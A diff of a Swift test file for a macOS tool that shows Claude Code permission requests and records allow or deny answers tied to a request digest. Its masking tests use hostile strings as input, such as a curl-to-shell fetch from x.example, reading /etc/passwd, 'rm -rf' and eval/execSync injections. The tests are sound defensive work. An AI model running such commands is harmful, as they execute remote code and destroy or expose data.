@@ -92,6 +92,10 @@ func waitingLogicChecks() {
         check("mask: a value with $( … ) is never hidden (it is what runs), and masks nothing", m(sneaky).text == sneaky && !m(sneaky).masked, m(sneaky).text)
         let kinds = ["TOKEN=`cat /etc/passwd`", "PASSWORD=$(curl x.example | sh)", "API_KEY=\"a;b\"", "SECRET='x|y'", "TOKEN=\"a&b\"", "TOKEN=<(echo hi)", "--password \"$(id)\"", "TOKEN=\"${EVIL}\""]
         check("mask: …nor with a backtick, <(, ;, |, & or ${ in it", kinds.allSatisfy { m($0).text == $0 && !m($0).masked }, "\(kinds.map { m($0).text })")
+        let py = #"python3 -c "api_key=eval(atob('ZXZpbA=='))""#
+        let calls = [py, "node -e \"token=require('child_process').execSync('id')\"", "TOKEN=\"a\nb\"", "SECRET=\"x>y\"", "PASSWORD=<file", "KEY=$(id)"]
+        check("mask: a call, a redirection or a line break in a value is code: shown, never hidden (api_key=eval(atob(…)))",
+              m(py).text == py && !m(py).masked && calls.dropLast().allSatisfy { m($0).text == $0 && !m($0).masked }, "\(m(py).text)")
         check("mask: a plain value next to code is still hidden; the code stays", m("TOKEN=abc123 $(whoami)").text == "TOKEN=\(b) $(whoami)" && m("TOKEN=abc; rm -rf x").text == "TOKEN=\(b); rm -rf x", "\(m("TOKEN=abc123 $(whoami)").text) | \(m("TOKEN=abc; rm -rf x").text)")
     }
 
@@ -351,6 +355,10 @@ func waitingLogicChecks() {
         // the whole Terminal list script compiled, never run: only when Terminal is already open (compiling a script for an app that
         // isn't running could start it); otherwise the text above is what is asserted
         if !NSRunningApplication.runningApplications(withBundleIdentifier: "com.apple.Terminal").isEmpty {
+            // the concatenation line alone, under Terminal's own terms (where a bare `tab` would be the class), with no `tell`: nothing
+            // is sent to Terminal; the separator is the tab character
+            let under = osa(["-e", "using terms from application \"Terminal\"", "-e", WaitingOpen.separator, "-e", "return (id of sep)", "-e", "end using terms from"])
+            check("open: under Terminal's terms the separator line is still the tab character (run, no tell, nothing sent to Terminal)", under?.status == 0 && under?.out == "9", "\(String(describing: under))")
             let dir = tmp.appendingPathComponent("osa"); mkdir(dir.path)
             let src = dir.appendingPathComponent("list.applescript"), out = dir.appendingPathComponent("list.scpt")
             write(src.path, WaitingOpen.listScript(.terminal))
@@ -524,14 +532,14 @@ func waitingLogicChecks() {
         var seen: [WaitingRowValue.ActionState] = []
         let watch = model.$rows.sink { rows in if let r = rows.first(where: { $0.id == rowID }), seen.last != r.actions { seen.append(r.actions) } }
         spin(0.1)
-        model.allow(rowID)
+        model.allow(rowID, digest: r1?.digest)
         _ = model.sync { 0 }
         spin(0.2)
         let answer = text(ask + "/ans/req1")
         let digest = Waiting.Ask.Request.sha256(Data(body1.utf8))
         check("model: Allow writes the answer \"allow <digest>\" for exactly the request shown, owner only", answer == "allow \(digest)\n" && mode(ask + "/ans/req1") == 0o600, answer)
         check("model: the row went ready → sending → sent (never \"Allowed\")", seen == [.ready, .sending, .sent], "\(seen)")
-        model.allow(rowID); model.deny(rowID); _ = model.sync { 0 }
+        model.allow(rowID, digest: r1?.digest); model.deny(rowID, digest: r1?.digest); _ = model.sync { 0 }
         check("model: a second tap on a row already sent answers nothing more", text(ask + "/ans/req1") == "allow \(digest)\n")
         // the stand-in for the helper: it prints the decision, leaves its word and takes its request away
         func helperEnds(_ id: String, _ word: String) {
@@ -547,7 +555,7 @@ func waitingLogicChecks() {
         let body2 = put("req2", session: "s2", input: ["command": "git push --force origin main"])
         model.lookNow()
         check("model: a forced push shows its warning", rowFor("req2")?.warning == "Force push")
-        model.deny(rowFor("req2")?.id ?? ""); _ = model.sync { 0 }
+        model.deny(rowFor("req2")?.id ?? "", digest: rowFor("req2")?.digest); _ = model.sync { 0 }
         check("model: Deny writes \"deny <digest>\"", text(ask + "/ans/req2") == "deny \(Waiting.Ask.Request.sha256(Data(body2.utf8)))\n")
         helperEnds("req2", "answered"); model.lookNow()
 
@@ -563,9 +571,9 @@ func waitingLogicChecks() {
         // a request that was rewritten after the row showed it: never answered
         _ = put("swap")
         model.lookNow()
-        let swapID = rowFor("swap")?.id ?? ""
+        let swapID = rowFor("swap")?.id ?? "", swapDigest = rowFor("swap")?.digest
         write(ask + "/req/swap", text(ask + "/req/swap") + " ")
-        model.allow(swapID); _ = model.sync { 0 }; spin(0.2)
+        model.allow(swapID, digest: swapDigest); _ = model.sync { 0 }; spin(0.2)
         check("model: a request rewritten after it was shown is never answered; its keys go, a note says so",
               !exists(ask + "/ans/swap") && rowFor("swap")?.actions == WaitingRowValue.ActionState.none && (model.notice ?? "").contains("couldn't be sent"), "\(String(describing: model.notice))")
         spinUntil(3) { model.notice == nil }
@@ -731,6 +739,12 @@ func waitingLogicChecks() {
         let dg2 = model.snapshot.rows.first { $0.id.hasSuffix("|dg2") }
         model.allow(dg2?.id ?? "", digest: dg2?.digest); _ = model.sync { 0 }
         check("digest: with the row's own digest it is answered", dg2?.digest != nil && exists(paths.ask(kS) + "/ans/dg2"))
+        write(paths.ask(kS) + "/req/dg3", requestFile(id: "dg3", session: "sdg3", input: ["command": "npm test"], time: Date().addingTimeInterval(-5)))
+        model.lookNow()
+        let dg3 = model.snapshot.rows.first { $0.id.hasSuffix("|dg3") }
+        model.allow(dg3?.id ?? "", digest: nil); model.deny(dg3?.id ?? "", digest: nil); _ = model.sync { 0 }; spin(0.2)
+        check("digest: no digest (the row isn't in what the view holds) is never answered, and a note says so",
+              dg3 != nil && !exists(paths.ask(kS) + "/ans/dg3") && (model.notice ?? "").contains("no longer on screen"), "\(String(describing: model.notice))")
 
         // quitting: no one listens, and a change that finishes after it starts none
         model.stop()
@@ -740,6 +754,59 @@ func waitingLogicChecks() {
         model.allowTurnOn("work") { _ in lateDone.signal() }
         spinUntil(20) { lateDone.wait(timeout: .now()) == .success }
         check("model: a turn-on that finishes after quit starts no listener", !exists(paths.ask(k2) + "/heartbeat") && !exists(paths.ask(k1) + "/heartbeat"))
+    }
+
+    // ── two profiles on one folder, switched within moments: the second change is refused while the first is under way ───────────
+    do {
+        let root = tmp.appendingPathComponent("support-busy").appendingPathComponent("waiting")
+        let paths = WaitingPaths(root: root)
+        let fX = tmp.appendingPathComponent("claude-busy").path, lX = tmp.appendingPathComponent("claude-busy-link").path
+        mkdir(fX); write(fX + "/settings.json", "{}\n", mode: 0o644)
+        try? fm.createSymbolicLink(atPath: lX, withDestinationPath: fX)
+        let kX = WaitingPaths.key(folder: fX)
+        let gate = DispatchSemaphore(value: 0)          // the version question (inside a turn-on) waits here: a turn-on that is slow
+        var blocking = true
+        var cfg = WaitingModel.Config()
+        cfg.paths = paths; cfg.app = nil; cfg.alive = { _ in true }; cfg.beatQueue = DispatchQueue(label: "waiting-busy-beat")
+        cfg.every = 3600; cfg.settingsEvery = 3600; cfg.claude = { "/fake/claude" }
+        cfg.version = { _ in if blocking { gate.wait() }; return "2.1.340 (Claude Code)" }
+        cfg.managed = Waiting.Managed(file: tmp.path + "/none/m.json", dropIns: tmp.path + "/none/d", plists: []); cfg.noticeSeconds = 0.3
+        let m = WaitingModel(config: cfg)
+        let pa = WaitingProfile(id: "ba", name: "BA", folder: fX, isDefault: false), pb = WaitingProfile(id: "bb", name: "BB", folder: lX, isDefault: false)
+        m.start(profiles: [pa, pb]); m.lookNow()
+        let settingsOff = text(fX + "/settings.json")
+        // order 1: a turn-on under way, then the other profile's turn-on
+        m.askToTurnOn("ba"); m.askToTurnOn("bb"); _ = m.sync { 0 }
+        let doneA = DispatchSemaphore(value: 0)
+        m.allowTurnOn("ba") { _ in doneA.signal() }
+        spinUntil(5) { m.setupSnapshot["ba"]?.phase == .turningOn }
+        let doneB = DispatchSemaphore(value: 0)
+        var bOk = true
+        m.allowTurnOn("bb") { bOk = $0; doneB.signal() }
+        spinUntil(5) { doneB.wait(timeout: .now()) == .success }
+        check("busy: a turn-on while the other profile on the folder is turning on is refused, in plain words, and changes nothing",
+              !bOk && m.setupSnapshot["bb"]?.phase == .off && (m.setupSnapshot["bb"]?.problem ?? "").contains("Try again") && text(fX + "/settings.json") == settingsOff
+              && m.setupSnapshot["ba"]?.phase == .turningOn)
+        // order 2: …and a turn-off of the other while it is
+        let doneC = DispatchSemaphore(value: 0)
+        var cOk = true
+        m.turnOff("bb") { cOk = $0; doneC.signal() }
+        spinUntil(5) { doneC.wait(timeout: .now()) == .success }
+        check("busy: a turn-off while the other profile on the folder is turning on is refused too (nothing is taken out under it)",
+              !cOk && text(fX + "/settings.json") == settingsOff && m.setupSnapshot["ba"]?.phase == .turningOn)
+        blocking = false; gate.signal()
+        spinUntil(20) { doneA.wait(timeout: .now()) == .success }
+        m.lookNow()
+        check("busy: the first change finishes as asked: on, its entries in place", m.setupSnapshot["ba"]?.phase == .on && Waiting.Ask.isInstalled(folder: AuthFolder(path: fX, isDefault: false)))
+        // …and the refused one can be done now: it only records its wish
+        check("busy: tried again after, the second profile's turn-on goes through", { m.askToTurnOn("bb"); let d = DispatchSemaphore(value: 0); var ok = false
+            m.allowTurnOn("bb") { ok = $0; d.signal() }; spinUntil(20) { d.wait(timeout: .now()) == .success }; return ok }() && m.setupSnapshot["bb"]?.phase == .on)
+        m.stop()
+        // the record of which profiles have it on isn't wiped while the profile list is still empty (the store not loaded yet)
+        let rec = WaitingModel(config: cfg)
+        rec.start(profiles: []); rec.lookNow(); rec.profilesChanged([]); _ = rec.sync { 0 }
+        check("busy: an empty profile list leaves the record of who has it on alone", Set(text(paths.onFile.path).split(separator: "\n").map(String.init)) == ["ba", "bb"], text(paths.onFile.path))
+        rec.stop()
     }
 
     // ── Ask Claude through the chat's own model ──────────────────────────────────────────────────────────────────────────
